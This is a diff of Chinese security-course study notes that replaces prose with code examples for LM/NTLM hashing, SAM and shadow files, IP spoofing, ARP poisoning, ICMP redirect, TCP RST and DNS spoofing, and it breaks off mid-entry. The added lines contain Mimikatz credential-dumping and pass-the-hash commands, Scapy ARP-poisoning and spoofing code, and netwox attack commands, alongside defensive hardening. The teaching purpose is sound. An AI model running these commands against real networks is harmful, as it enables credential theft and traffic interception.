-        '早期 Windows 沿用的 **LM 协议**存在教科书级别的密码学设计错误，其生成 128 位哈希的流程如下：① 将明文口令**全部转换为大写**（直接丢弃大小写熵值，大幅提高碰撞率）；② **截断或补空字符至固定 14 字节**（超出 14 字符的部分被丢弃）；③ 将 14 字节**硬拆分为两个 7 字节独立分组**；④ 分别以每组 7 字节为 DES 密钥加密固定的 64 位 `"Magic"` 常量，拼成 128 位存储。这导致**无论用户设置 10 位还是 14 位口令，攻击者只需分别破解两个最多 7 字节的大写子串即可**！且网络认证时 8 字节挑战值明文传递，极易被嗅探离线破解。',
+        '1. Windows LM vs NTLM 哈希生成逻辑对比代码',
+        '```python\n# 伪代码直观对比 LM 致命分段缺陷 与 NTLM（UTF-16LE + MD4）\nimport hashlib\n\ndef lm_hash_insecure(password: str) -> bytes:\n    p = password.upper().encode("ascii")[:14].ljust(14, b"\\x00")  # ①全大写 ②截断/补零14B\n    k1, k2 = p[:7], p[7:]                                         # ③硬拆两段 7B（致命！）\n    magic = b"KGS!@#$%"\n    return des_encrypt(k1, magic) + des_encrypt(k2, magic)        # 独立加密，最大破解仅 7B\n\ndef ntlm_hash(password: str) -> str:\n    utf16 = password.encode("utf-16le")                           # 保留大小写与完整长度\n    return hashlib.new("md4", utf16).hexdigest()                  # 128 位 NTLM 哈希\n```',
       ],
       [
-        '2. NTLM 协议的改进与质询-应答认证七步流',
-        '**NTLM** 彻底废除了 LM 的大小写转换与 7 字节分段缺陷：直接将原始口令做 **Unicode 编码**后经 **MD4 散列**生成 128 位哈希，保留完整字符集与长度信息。在网络登录认证中，NTLM 采用安全的**质询-应答（Challenge-Response）**机制，确保**用户口令散列绝不在网络中明文传输**：① 客户端本地计算口令散列；② 客户端向服务器发送明文账号名；③ 服务器生成随机 Challenge 发给客户端；④ 客户端用本地口令散列加密 Challenge 生成 Response 回传；⑤ 服务器将“用户名 + Challenge + Response”三元组转交域控制器；⑥ 域控从 SAM/AD 库取出该用户口令散列对同一 Challenge 加密；⑦ 比对两份密文一致即通过认证。',
+        '2. NTLM 质询-应答七步流与 Pass-the-Hash（哈希传递）',
+        'NTLM 网络验证确保口令散列不入网：① 客户端本地算口令散列 → ② 发用户名 → ③ 服务器下发随机 Challenge（标准协议 8 字节）→ ④ 客户端用散列加密 Challenge 回传 Response → ⑤ 服务器把三元组转发域控 → ⑥ 域控查 SAM 取散列加密同一 Challenge → ⑦ 一致即通过。\n\n**Pass-the-Hash（PTH）攻击步骤**：正因为步骤④ 直接用 **NTLM 散列**充当密钥加密质询，攻击者一旦用 Mimikatz/`PWDump` 窃得某域管 NTLM 哈希，**根本无需破解明文**即可直接伪造身份横向移动：\n```text\n# Mimikatz 执行 Pass-the-Hash 演示（使用窃得的 NTLM 哈希直接拉起高权限会话）\nmimikatz # privilege::debug\nmimikatz # sekurlsa::pth /user:Administrator /domain:CORP /ntlm:<32位NTLM哈希>\n```',
       ],
     ],
     example:
-      '【高频剖析】假设某用户设置了 12 位混合大小写强口令 `AbcDef123456`，在启用 LM 哈希的旧系统上它会被转为 `ABCDEF12`（前 7 位 `ABCDEF1`）与 `23456\\0\\0`（后 7 位仅 5 个有效字符），后半段因含空填充字符极易被瞬间秒破！',
+      '【高频剖析】强口令 `AbcDef123456` 在启用 LM 哈希的旧系统上会被转为 `ABCDEF1` 与 `23456\\0\\0`，后半段只有 5 位有效大写字符加两个空字节，数秒内即被字典或彩虹表彻底攻破！',
   },
   kp38: {
     sections: [
       [
-        '1. SAM 数据库位置与安全保护',
-        'Windows 本地账户及其口令散列值由 **SAM（Security Account Manager，安全账号管理器）**统一管理，其核心存储分布在三处：① 主数据库文件 `%SystemRoot%\\system32\\config\\SAM`；② 历史修复备份文件 `%SystemRoot%\\repair\\SAM._`；③ 注册表分支 `HKLM\\SAM`。系统正常运行时 SAM 文件被内核独占锁定，需借助 SYSTEM 权限或离线挂载/专用导出工具（如 `PWDump`）方能读取哈希。',
+        '1. Windows SAM 三位置与 Mimikatz 完整操作命令',
+        'Windows 本地账户哈希保存于 SAM 数据库：`%SystemRoot%\\system32\\config\\SAM`、`%SystemRoot%\\repair\\SAM._`、注册表 `HKLM\\SAM`。早期 Windows WDigest SSP 为兼容 HTTP 摘要认证（RFC 2069/2617）将 AES/3DES 加密后的登录明文缓存在 **`lsass.exe`** 内存中：\n```text\n# 以管理员身份运行 Mimikatz（Win7 等旧系统可直接还原明文口令）\nmimikatz # privilege::debug\nmimikatz # sekurlsa::logonPasswords\n\n# Win10 及以上默认关闭 WDigest 明文缓存（以下注册表设为 1 才会重新开启，防御时应确保为 0）\nHKLM\\System\\CurrentControlSet\\Control\\SecurityProviders\\Wdigest\\UseLogonCredential = 0\n```',
       ],
       [
-        '2. Mimikatz 窃取 WDigest 内存明文原理与现代防护',
-        '开源安全工具 **Mimikatz** 闻名于直接从 Windows 认证进程 **`lsass.exe`** 的内存中提取明文登录密码、NTLM 哈希与 Kerberos 票据（支持哈希传递 PTH、票据传递 PTT 等后渗透利用）。其能够还原明文的底层技术原因在于：为兼容 RFC 2069 / RFC 2617 HTTP 摘要认证，Windows 的 **WDigest SSP** 组件会使用 AES/3DES 将用户登录明文加密缓存在 `lsass` 内存中以便按需解密，而研究者逆向定位了内存中的密文及解密密钥结构。实战命令为以管理员运行后执行 `privilege::debug` 提权，再运行 `sekurlsa::logonPasswords` 导出明文。为堵住该隐患，**Windows 10 及后续版本默认关闭了 WDigest 明文缓存**（除非攻击者获得管理员权修改注册表 `UseLogonCredential = 1` 强制重新启用）。',
+        '2. Linux `/etc/shadow` 完整结构示例与解析',
+        'Linux 将账号公开信息（`/etc/passwd`）与敏感口令哈希（`/etc/shadow`，仅 root 可读）分离存储。观察一条真实格式记录：\n```text\nalice:$6$sAlt9xK2$mV8qZ3pT...hashed...:19500:7:90:7:14::\n  │       │         │                    │   │ │  │ │  └─ 9. 保留字段\n  │       │         │                    │   │ │  │ └─ 8. 账号失效日期(空=永不)\n  │       │         │                    │   │ │  └─ 7. 过期后宽限天数\n  │       │         │                    │   │ └─ 6. 到期前警告天数\n  │       │         │                    │   └─ 5. 密码最长使用期限\n  │       │         │                    └─ 4. 密码最短使用期限\n  │       │         └─ 3. 上次改密距 1970-01-01 天数\n  │       └─ 2. $算法$随机盐$哈希值（$1$=MD5, $2a$=bcrypt, $5$=SHA-256, $6$=SHA-512）\n  └─ 1. 登录用户名\n```',
       ],
     ],
     example:
-      '【渗透防御对比】在 Win7 靶机中拿到管理员权限后运行 `sekurlsa::logonPasswords` 常可直接看到明文口令；而在默认配置的 Win10/11 主机中，WDigest 字段通常显示 `(null)`，正是因为系统默认关闭了明文缓存。',
+      '【渗透防御对比】在 Win7 靶机执行 `sekurlsa::logonPasswords` 常可直接看到明文密码；而在默认配置的 Win10/11 主机中 WDigest 显示 `(null)`。在 Linux 若发现 `/etc/shadow` 第 2 字段为 `!` 或 `*`，表示该账号被锁定禁止口令登录。',
   },
   kp39: {
     sections: [
       [
-        '1. 密码学存储防线：加盐（Salt）瓦解彩虹表',
-        '若系统直接对用户口令求裸哈希 $$H(\\text{Password})$$，不仅相同密码的哈希值完全一致（暴露同密用户），而且攻击者可利用预计算的通用彩虹表瞬间查表还原。引入**加盐（Salt）**后，系统为每个账户生成独立随机盐值并计算 $$H(\\text{Password} \\parallel \\text{Salt})$$ 存储（盐值随哈希一同明文保存即可）。如此一来，攻击者无法复用统一预计算彩虹表，必须针对每个用户的唯一盐值重新爆破，大幅拉升离线破解成本。',
+        '1. 加盐慢哈希（PBKDF2/bcrypt）vs 裸快速哈希（MD5）对比代码',
+        '```python\nimport hashlib, os, hmac\n\n# ❌ 危险做法：裸 MD5（无盐怕彩虹表，运算极快易被 GPU 每秒百亿次爆破）\nbad_hash = hashlib.md5(b"123456").hexdigest()\n\n# ✅ 安全做法：每用户独立随机盐（16 字节）+ PBKDF2-HMAC-SHA256 慢哈希（高迭代次数）\nsalt = os.urandom(16)\ndigest = hashlib.pbkdf2_hmac("sha256", b"StrongP@ss!2026", salt, iterations=600_000)\nstored_record = f"pbkdf2_sha256$600000${salt.hex()}${digest.hex()}"\n\n# 登录核验使用常量时间比较 hmac.compare_digest 防止时序侧信道攻击！\ncheck = hashlib.pbkdf2_hmac("sha256", b"StrongP@ss!2026", salt, iterations=600_000)\nassert hmac.compare_digest(check, digest)\n```\n生产环境优先选用 **Argon2id**、**bcrypt** 或 **scrypt** 等自带抗 GPU 内存硬化特性的口令派生算法。',
       ],
       [
-        '2. Windows 本地安全策略与系统级口令加固',
-        '在主机侧，应通过“本地安全策略”精细配置五大口令规则：① **密码长度最小值**（禁止设为 0 允许空密码）；② **密码必须符合复杂性要求**（长度不少于 6 字符；至少涵盖大写、小写、数字、非字母数字如 `!$#%`、Unicode 这 **5 类中的 3 类**；且不能包含用户账户名中连续 3 个及以上字符）；③ **强制密码历史**（记住最近 N 个旧密码禁止重复使用）；④ **密码最长/最短使用期限**（最长 0–999 天，0 表示永不过期；**最短使用期限**专门配合强制密码历史使用，防止用户短时间内连续改密 N 次绕回原密码）；⑤ **账户锁定策略**（多次输错自动锁定以防在线爆破）。同时配合系统级加固：分区采用 **NTFS**、严管默认账户、关闭不必要服务与端口、禁止匿名空连接。',
+        '2. Windows 五项本地安全策略与系统加固',
+        '控制面板 → 管理工具 → 本地安全策略：① **密码长度最小值**（禁止为 0 允许空密；早期 XP 最多 28 字符）；② **密码必须符合复杂性要求**（长度 ≥ 6、5 类字符中至少含 3 类：大写/小写/数字/非字母数字 `!$#%`/Unicode、不含用户名连续 ≥ 3 字符）；③ **强制密码历史**；④ **密码最长（0–999 天）/最短使用期限**（防用户瞬间刷满历史绕回旧密）；⑤ **账户锁定策略**。系统加固：分区用 **NTFS**、关多余服务/端口、禁匿名空连接。',
       ],
     ],
     example:
-      '【策略联动考题】某管理员仅开启了“强制密码历史 = 5”却将“密码最短使用期限”设为 0 天，有什么漏洞？答：用户可以在 1 分钟内连续修改 5 次临时密码，第 6 次即可合法改回原来的旧密码，从而绕过密码历史策略！',
+      '【策略联动考题】某管理员仅开启“强制密码历史 = 5”却把“密码最短使用期限”设为 0 天，会产生什么漏洞？答：用户可一分钟内连续修改 5 次临时密码，第 6 次合法改回原旧密码，彻底绕过密码历史策略！',
   },
   kp40: {
     sections: [
       [
-        '1. TCP/IP 协议栈先天气质与四大攻击模式',
-        '互联网诞生初期面向互信学术网络，TCP/IP 各层协议设计普遍“重连通、轻认证、缺加密”，形成从下到上的全栈攻击面：接口层（以太网广播明文、无 MAC 认证）、互联层（IPv4 无源地址验证、分片缺陷、ARP/ICMP 无认证）、传输层（TCP 半连接队列瓶颈、序列号弱会话认证）、应用层（DNS 事务 ID 弱验证、HTTP 明文）。针对协议栈的攻击可归纳为**四大基本模式**：① **被动截获**（嗅探/监听，破机密性）；② **篡改**（破完整性）；③ **中断**（DoS，破可用性）；④ **伪造**（Spoofing，破真实性）。',
+        '1. TCP/IP 四层缺陷、MITM 与 Python Scapy 原始包构造',
+        'TCP/IP 各层普遍缺乏内生认证与加密，衍生被动截获、篡改、中断、伪造四大攻击模式与 **MITM**（Mallory 双向建连转发，如米特尼克拦截克利夫特 Hicom 邮件窃取 0day）。\n```python\n# Python Scapy 构造并发送自定义协议包示例（仅限授权实验网段！）\nfrom scapy.all import IP, TCP, ICMP, send\n\n# ① 伪造源 IP 发送 ICMP Echo 请求（等价于 netwox 41）\nsend(IP(src="172.31.4.180", dst="172.31.4.200") / ICMP(type=8, code=0), verbose=0)\n\n# ② 构造单个伪造源 IP 的 TCP SYN 报文\nsend(IP(src="10.0.0.99", dst="172.31.4.200") / TCP(dport=80, flags="S"), verbose=0)\n```',
       ],
       [
-        '2. 中间人攻击（MITM）与报文构造工具链',
-        '**中间人攻击（MITM）**是将截获、篡改与伪造融为一体的高阶组合攻击：Mallory 分别与 Alice、Bob 建立独立会话，对 Alice 冒充 Bob、对 Bob 冒充 Alice，双向透明转发数据的同时完整窃听、按需篡改并注入假消息。课程巧妙借“象棋小白同时约战两位国际大师”以及第六章函数 Hook 说明广义 MITM 思想。开展协议层攻防测试常用的报文捕获与伪造工具链包括：底层 **Raw Socket**、C 语言 **`Libnet`**、Python **`Scapy`**，以及内置 200 余种发包模块的 **`Netwox`**（重点记住：`netwox 41` IP 源欺骗、`netwox 76` SYN Flood、`netwox 78` TCP RST 重置）。',
+        '2. `Netwox` 工具箱四大必记编号',
+        '课程重点演示了多功能发包工具 `netwox number [parameters...]`：\n- **`netwox 41`**：伪造 IP/ICMP 源地址数据包\n- **`netwox 76`**：发动 TCP SYN Flood 泛洪攻击\n- **`netwox 78`**：监听并向指定目标发送 TCP RST 强行重置连接\n- **`netwox 86`**：发动 ICMP 路由重定向劫持攻击',
       ],
     ],
     example:
-      '【历史案例】1994 年凯文·米特尼克入侵 Hicom 电邮系统阻断白帽黑客克利夫特发往 DEC 公司的 0day 报告邮件并冒充回复套取细节，正是现实世界中经典的非对称中间人攻击。',
+      '【广义 MITM】课件把第 6 章的 **函数 Hook（钩子）** 与“象棋小白同时约战两位国际大师”都类比为广义中间人模型：本质都是在调用/通信路径上双向拦截请求与响应数据。',
   },
   kp41: {
     sections: [
       [
-        '1. IP 源地址欺骗原理与 On-Path / Off-Path 分界',
-        'IP 协议转发机制遵循“只看目的地址、不管源地址”的原则，路由器绝不会核实数据包中填写的源 IP 是否真正属于发包主机。基于攻击者能否监听到目标服务器的响应包，IP 欺骗分为两种截然不同的场景：① **On-Path Spoofing（路径上）**：攻击者处于网关、恶意路由器或经 ARP/ICMP 劫持位于通信路径上，能够直接嗅探回包并轻松完成交互；② **Off-Path Spoofing（盲攻击）**：攻击者不在路径上，无法看到服务器 C 回复给被冒充主机 B 的 `SYN+ACK`，1985 年由 Robert Morris 提出理论，1994 年被凯文·米特尼克实战用于攻陷下村勉的 r-services 信任主机。',
+        '1. `netwox 41` 伪造 ICMP 完整输出与 `nmap -D` 诱饵扫描',
+        '还原课件第八章（1）真实实验输出（真实源 IP 为 `172.31.4.210`，伪造为 `172.31.4.180`）：\n```bash\n# 1. netwox 41 伪造源 IP 的 ICMP Echo Request\nnetwox 41 -j 128 -k 1 -l 172.31.4.180 -m 172.31.4.200 -o 8\n# 输出关键字段：\n# IP: version=4, ttl=0x80(128), protocol=1(ICMP), source=172.31.4.180, destination=172.31.4.200\n# ICMP4_echo request: type=8, code=0\n\n# 2. Nmap 诱饵混淆扫描（真实扫描 IP 混入伪造源队列“法不责众”）\nnmap -sS -p 8080 172.31.4.200 -D 172.31.4.180\n```',
       ],
       [
-        '2. 盲攻击核心条件、典型场景与四项根治防护',
-        '完成 Off-Path TCP 盲攻击必须攻克两大难关：① **先对受信任主机 B 发动 DoS 使其丧失响应能力**（否则 B 收到来自 C 的意外 `SYN+ACK` 会立刻回发 `RST` 摧毁连接）；② 事先多次采样并成功**预测目标服务器 C 的下一个初始序列号（ISN）**，从而盲发 `ACK = 猜测 ISN + 1` 完成三次握手。除伪造信任会话外，IP 源欺骗还广泛用于无需回包的 **DoS/反射放大攻击**（Smurf/UDP 反射）和 **`nmap -D` 诱饵混淆扫描**（将真实 IP 混入假源 IP 队列实现“法不责众”）。有效防护四项并举：**随机化 TCP ISN**（终结盲猜）、**摒弃基于 IP 的信任策略**改用密码学认证、部署 **IPsec/HTTPS** 加密、在路由器网关配置**入站与出站源地址过滤（Ingress / Egress Filtering）**。',
+        '2. Off-Path 盲攻六步复盘与四项根治防护',
+        '1994 年米特尼克攻陷下村勉主机复盘：① 对受信任主机 B 发动 DoS 使其失能（防回 `RST`）；② 采样预测目标服务器 C 的 TCP ISN；③ 以 `IP(B)` 为源向 C 发 `SYN`；④ C 向 B 回 `SYN+ACK`（因 B 瘫痪无应答）；⑤ 攻击者盲发 `IP(B)` 的 `ACK = 猜测 ISN + 1`；⑥ 建立伪造会话入侵 `r-services`！下村勉借 `tcpdump` 与人工日志分析发觉破案。\n防护四法：**① 随机化 TCP ISN；② 弃用基于 IP 的信任策略改用强认证；③ IPsec/HTTPS 加密；④ 路由器开启 Ingress/Egress Filtering（入/出站源地址过滤）**。',
       ],
     ],
     example:
-      '【工具与法律双警示】实验中可用 `netwox 41` 伪造任意源 IP 的 ICMP 包，或用 `nmap -sS -p 8080 目标IP -D 诱饵IP` 演示混淆扫描；但课件特别强调我国《刑法》第 285/286 条红线，一切测试须严守合法授权边界。',
+      '【法律警示】我国《刑法》第 285/286 条严禁未授权入侵、控制与破坏计算机信息系统，一切发包与欺骗实验均必须在完全隔离的本地授权实验靶场内开展！',
   },
   kp42: {
     sections: [
       [
-        '1. ARP 工作机理与“无状态刷缓存”缺陷',
-        '子网内部数据帧传输依赖物理 MAC 地址，**ARP（RFC 826）**通过广播请求（Opcode `0x1`，问“谁拥有某 IP？”）与单播应答（Opcode `0x2`，答“我拥有该 IP，我的 MAC 是……”）动态建立 IP ↔ MAC 映射。为避免每发一个 IP 包就广播一次，主机将映射关系暂存在 **ARP 缓存表**（`arp -a` 查看，`arp -s` 静态绑定）。其致命安全弱点在于两点：① 协议无任何身份认证，任何人都能冒充应答；② **ARP 缓存更新机制缺乏状态校验**，主机即使从未发出过 ARP 请求，也会直接采纳收到的免费/主动 ARP 应答并覆写旧缓存。',
+        '1. ARP 欺骗原理与 Scapy 双向投毒演示代码',
+        'ARP（RFC 826）动态缓存允许在未发请求时直接接受主动 Reply 刷写，因此攻击者可发动抢答查询、主动投毒或双向网关欺骗：\n```python\n# 授权靶场演示：向受害机与网关双向发送伪造 ARP Reply (op=2)，同时须开启系统 IP 转发！\n# Linux 开启转发命令：sudo sysctl -w net.ipv4.ip_forward=1\nfrom scapy.all import ARP, send\n\n# 欺骗受害主机 A：谎称网关(172.31.4.1) 的 MAC 是攻击机 MAC\nsend(ARP(op=2, psrc="172.31.4.1", pdst="172.31.4.200", hwdst="aa:bb:cc:dd:ee:01"), verbose=0)\n# 欺骗网关：谎称受害主机 A(172.31.4.200) 的 MAC 是攻击机 MAC\nsend(ARP(op=2, psrc="172.31.4.200", pdst="172.31.4.1", hwdst="00:11:22:33:44:55"), verbose=0)\n```',
       ],
       [
-        '2. 三种 ARP 欺骗模式与局域网防御策略',
-        'ARP 欺骗呈现三种进阶形态：① **抢答 ARP 查询**——嗅探到局域网广播询问时，以更快速度回复伪造的 IP-MAC 映射；② **主动投毒应答**——不等查询，周期性向受害者灌入伪造 ARP Reply 刷新其动态缓存；③ **网关 ARP 欺骗（最常用 MITM 手法）**——同时向受害机发送“网关 IP = 攻击机 MAC”且向网关发送“受害机 IP = 攻击机 MAC”的双向投毒报文，并在攻击机开启路由转发，令受害机出入外网的所有流量无感流经攻击机，进而实施明文嗅探、会话劫持甚至网页挂马（若不开转发则直接造成断网 DoS）。防御措施：核心服务器与主机**静态绑定网关 IP-MAC（`arp -s`）**、部署 ARP 防火墙与交换机动态检测（DAI）、合理划分 VLAN 隔离广播域，并采用 HTTPS/SSH 等上层加密传输。',
+        '2. `arp -s` 静态绑定与局域网综合防线',
+        '```bash\n# 查看当前动态/静态 ARP 缓存表\narp -a\n# Windows / Linux 静态绑定关键网关 IP 与真实 MAC（防动态投毒覆盖）\narp -s 172.31.4.1 00-11-22-33-44-55\n```同时配合交换机 **DAI（动态 ARP 检测）**、部署 ARP 防火墙、划分 VLAN 缩小广播域，并在应用层坚持 HTTPS/SSH 加密传输。',
       ],
     ],
     example:
-      '【故障诊断】局域网内多台主机频繁出现网速极慢或间歇性断网，且 `arp -a` 发现网关 IP 对应的 MAC 地址与局域网内某台普通 PC 相同，几乎可以断定内网爆发了网关 ARP 欺骗攻击。',
+      '【“黄蓉交作业”三场景对应】① 抢答老师问询邮箱 → **抢答 ARP 查询**；② 不等提问主动喊“郭靖邮箱是……” → **主动投毒应答**；③ 喊“洪七公换邮箱了” → **网关 ARP 欺骗**（接管全部流量）！',
   },
   kp43: {
     sections: [
       [
-        '1. ICMP 路由重定向劫持机理',
-        'ICMP Redirect（路由重定向）原本是网络层一项善意的路径优化机制：当主机 A 把发往某外网的包交给默认网关 R1，而 R1 发现同网段另一台路由器 R2 离目标更近时，R1 会发回一条 ICMP 重定向报文告知主机 A “今后发往该目标请直接转交 R2”。然而，**ICMP 重定向报文缺乏源身份认证**。攻击者只需伪造源 IP 为合法默认网关 R1，向受害主机 A 发送一条“建议改走新路由器（填攻击机 IP）”的虚假重定向报文，同时开启攻击机 IP 转发功能，即可在三层静默篡改受害主机的路由表，成功把目标流量引向自身。',
+        '1. `netwox 86` 攻击命令与受害主机 `route print` 路由表前后对比',
+        '还原课件第八章（1）p81–82 真实实验：攻击者 `172.31.4.210` 冒充默认网关 `172.31.4.1` 向受害者 `172.31.4.200` 注入 ICMP Redirect：\n```bash\n# 发动 ICMP 路由重定向劫持（-g 新网关设为攻击机，-i 冒充真网关 IP）\nnetwox 86 -f "host 172.31.4.200" -g 172.31.4.210 -i 172.31.4.1\n```\n对比受害主机攻击前后的 Windows `route print` 路由表（注意新增的两条精确 `/32` 路由直接把流量导给了攻击机 `172.31.4.210`！）：\n```text\n# 攻击前：全部外网流量均发往合法默认网关 172.31.4.1\n0.0.0.0          0.0.0.0          172.31.4.1    172.31.4.200   30\n\n# 攻击后：新增两条 /32 主机路由（Metric=1 优先级高于默认路由！）\n202.106.0.20     255.255.255.255  172.31.4.210  172.31.4.200    1   <-- 被劫持!\n202.108.22.5     255.255.255.255  172.31.4.210  172.31.4.200    1   <-- 被劫持!\n```',
       ],
       [
-        '2. 攻击危害场景与系统加固措施',
-        '一旦 ICMP 重定向得手，攻击者便从局域网旁路（Off-Path）跃升为路径上节点（On-Path），随后可无缝展开明文口令嗅探、数据篡改、TCP RST 重置或 DNS 欺骗等组合攻击。防护思路清晰直接：① 在终端主机与网关路由器策略上**直接禁止接收或过滤不可信的 ICMP 路由重定向报文**；② 在更高层全面推行 IPsec、TLS/HTTPS 等端到端加密与完整性保护协议，即使网络路径被劫持也能守住数据机密性与真实性。',
+        '2. ICMP 重定向加固配置',
+        '```bash\n# Linux 内核永久禁用接受与发送 ICMP 重定向报文\nsudo sysctl -w net.ipv4.conf.all.accept_redirects=0\nsudo sysctl -w net.ipv4.conf.default.accept_redirects=0\nsudo sysctl -w net.ipv4.conf.all.send_redirects=0\n# 边界防火墙过滤非本地网关或异常类型的 ICMP Type 5 Redirect\nsudo iptables -A INPUT -p icmp --icmp-type redirect -j DROP\n```',
       ],
     ],
     example:
-      '【层级对照】ARP 欺骗污染的是二层“IP-MAC 映射表”（影响同网段转发及默认网关 MAC），而 ICMP 重定向污染的是三层“路由表”（精确重定向特定目的网段或主机的下一跳 IP）。',
+      '【“谎言还是真话”现象】当攻击机 `172.31.4.210` 开启转发把数据包转回同网段的真网关 `172.31.4.1` 时，若攻击机自身协议栈未禁用 `send_redirects`，它会反过来给受害者发 ICMP 重定向说“还是真网关更近”，导致劫持路径瞬间恢复！',
   },
   kp44: {
     sections: [
       [
-        '1. TCP RST 协议状态机与攻击生效双条件',
-        'TCP 首部的 `RST`（Reset）标志位用于异常情况下立即中止连接（如未建连收到包、关闭端口收到 SYN 或序列号错乱）。接收方收到 RST 时首先校验其 **SEQ 序列号是否有效（落入当前 TCP 接收窗口内）**：若本端处于 `LISTEN` 则忽略；若处于 **`SYN-RECEIVED` 则退回 `LISTEN`**；若处于 **`ESTABLISHED` 及其他任意状态则直接关闭连接进入 `CLOSE`**。因此，伪造 TCP RST 攻击生效必须同时满足两个严格条件：① **四元组（源 IP、目的 IP、源端口、目的端口）与合法连接完全一致**；② **SEQ 序列号准确落在接收方当前窗口内**。',
+        '1. TCP RST 协议状态机、`netwox 78` 演示与双向拦截',
+        'TCP 首部 `RST` 用于异常强拆连接。收到有效 `SEQ` 的 RST 后：`LISTEN` 忽略；**`SYN_RECEIVED` 退回 `LISTEN`**；**`ESTABLISHED` 及其他状态直接进入 `CLOSE`**。\n```bash\n# 课件实验：监听并自动伪造 TCP RST 重置与 172.*.*.188 相关的所有连接\nnetwox 78 -i "172.*.*.188"\n\n# 报文伪造逻辑：截获 A(SEQ=X, ACK=Y) <-> B(SEQ=Y+1, ACK=X+1)\n# 攻击机 C 伪造 SRC=A, SEQ=X+2, ACK=Y+2, Flags=RST 发往 B，同时伪造 SRC=B 发往 A！\n```',
       ],
       [
-        '2. On-Path 瞬杀 vs Off-Path 盲攻复杂度及四大场景',
-        '若攻击者处于 **On-Path**（位于通信路径上），可直接嗅探通信报文精准读取四元组与当前 SEQ，随后结合 IP 欺骗分别向客户端和服务器发送伪造 RST（如 `netwox 78 -i "目标IP"`）瞬间斩断会话。相反，若处于 **Off-Path** 无法监听，攻击者必须同时盲猜 32 位 SEQ（$$2^{32}$$）与 16 位随机源端口（$$2^{16}$$），组合空间高达 $$2^{48}$$；据 Cisco 学者（Convery & Franz, 2003）测算，即便以 62.5 Kpps 发包速率盲打也需要长达 142 年，工程上几乎不可行。TCP RST 的四大典型应用场景包括：恶意 DoS 断连、安全设备主动重置入侵连接、云厂商关闭未备案 Web 站点（On-Path）以及国家级防火墙（GFW）会话阻断。',
+        '2. Off-Path 盲攻数学不可行性与四大场景',
+        '若不在路径上无法嗅探四元组与当前 `SEQ`，盲猜 32 位 `SEQ`（$$2^{32} \\approx 4.29 \\times 10^9$$）和 16 位随机源端口（$$2^{16} = 65{,}536$$）组合空间高达 $$2^{48}$$；Cisco 研究（Convery & Franz, 2003）表明即便以 62.5 Kpps 发包也需要 **142 年**，实际不可行。典型场景：恶意 DoS、重置入侵连接、云厂商关闭未备案站点（**On-Path**）、GFW 会话阻断。',
       ],
     ],
     example:
-      '【思考题解析】课件提问：“主机端直接配置忽略所有收到的 RST 包有用吗？”答：治标不治本，因为 On-Path 攻击者会**同时向客户端和服务器端双向发送伪造 RST**，只要对端（服务器）接受了伪造 RST 关闭连接，单方面忽略 RST 依然无法继续通信！',
+      '【思考题】客户端配置内核丢弃一切入站 RST 包能否彻底防御 GFW 或 On-Path RST？答：**不能**，因为 On-Path 节点会**同时向客户端和服务器双向发送伪造 RST**，服务器断连后通信同样终止！',
   },
   kp45: {
     sections: [
       [
-        '1. On-Path DNS 欺骗的“竞赛法则”与有状态防火墙代理',
-        '由于标准 DNS 基于无连接 UDP 53 端口且缺乏加密认证，处于 **On-Path** 位置的攻击者嗅探到受害者的 DNS 查询包后，瞬间即可集齐全部匹配参数（源/目的 IP、源端口、16 位事务号 QueryID 与查询域名），立即伪造指向恶意钓鱼 IP 的 DNS 应答发回受害者。依据**竞赛法则（Race Condition）**：攻击者位于本地路径上往返延迟远短于远端权威 DNS 服务器，受害者先收到伪造响应便直接采纳并写入缓存，随后到达的真实响应反被丢弃！防御关键是推广 **DNSSEC** 数字签名校验、采用加密 DNS 并增强端口与 QueryID 随机性。在 SYN Flood 防御方面，除 **SYN Cookie** 外，还可部署**有状态防火墙（三次握手代理）**：由代理防火墙先与客户端完成完整握手，将连接状态划分为 **NEW / GOOD / BAD**，仅把通过检验的 GOOD 连接转发给受保护服务器。',
+        '1. On-Path DNS 欺骗竞赛法则与有状态防火墙代理',
+        'On-Path 攻击者嗅探 UDP 53 查询瞬间集齐 IP、源端口、QueryID 与域名，抢先注入虚假应答；按**竞赛法则**，先到的伪造包被采纳、后到的真应答被丢弃（Off-Path Kaminsky 缓存投毒与 SSL 剥离详见 **`kp56`**）。\n防御 SYN Flood 除 SYN Cookie 外，还可部署**有状态防火墙（三次握手代理）**：代理代服务器完成完整握手，将连接状态标为 **NEW / GOOD / BAD**，仅放行 GOOD 至后端。',
       ],
       [
-        '2. TCP/IP 四层安全协议栈与下一代 IPv6 演进',
-        '修补 TCP/IP 协议栈缺陷的终极路径是部署分层安全协议：① **网络接口层**：无线加密 WPA/WPA2、统一准入认证 **802.1X**；② **网络互联层**：**IPsec 协议簇**，由两大核心协议组成——**AH（认证头）**提供数据完整性、数据源验证与抗重放（**不提供机密性加密**），**ESP（封装安全载荷）**则同时提供**机密性、完整性、数据源验证与抗重放**；③ **传输层**：**TLS/SSL** 提供可靠端到端加密认证；④ **应用层**：HTTPS、SSH、SFTP、S/MIME、SET、DNSSEC。下一代协议 **IPv6** 拥有海量地址空间（极大抑制主动扫描与蠕虫扩散）、更小路由表、内置自动配置与更强网络层安全支持，并且**彻底取消了 ARP 协议**；但因互联网底层信任锚缺失，欺骗类攻击仍需上层认证与加密持续防控。',
+        '2. 四层安全协议栈协同与 IPv6 安全演进',
+        '```text\n[应用层]     HTTPS · SSH · SFTP · S/MIME · SET · DNSSEC (BIND: dnssec-validation auto;)\n[传输层]     TLS / SSL  (加密、防篡改、端点认证)\n[网络互联层] IPsec      (AH: 完整性+认证+抗重放 [不加密] | ESP: +机密性加密!)\n[网络接口层] WPA/WPA2/WPA3 · 802.1X 统一接入认证\n```\n**IPv6** 彻底**取消了 ARP 协议**（由邻居发现协议取代），超大地址空间显著抑制主动扫描与蠕虫扩散，原生增强加密与自动配置；但因互联网底层信任锚缺失，欺骗类攻击仍需上层强认证防御。',
       ],
     ],
     example:
-      '【协议辨析】需要在网络层同时保障数据包的“防窃听（机密性）”与“防篡改（完整性）”时，应选用 IPsec 的 **ESP** 协议，而不能单独使用仅保完整与认证的 **AH** 协议。',
+      '【协议辨析】需要在网络层同时保障“防窃听（机密性）”与“防篡改（完整性）”时，必须选用 IPsec 的 **ESP** 协议，而不能单独使用 **AH**。',
   },
   kp46: {
     sections: [
       [
-        '1. IEEE 802 无线家族与卫星通信概览',
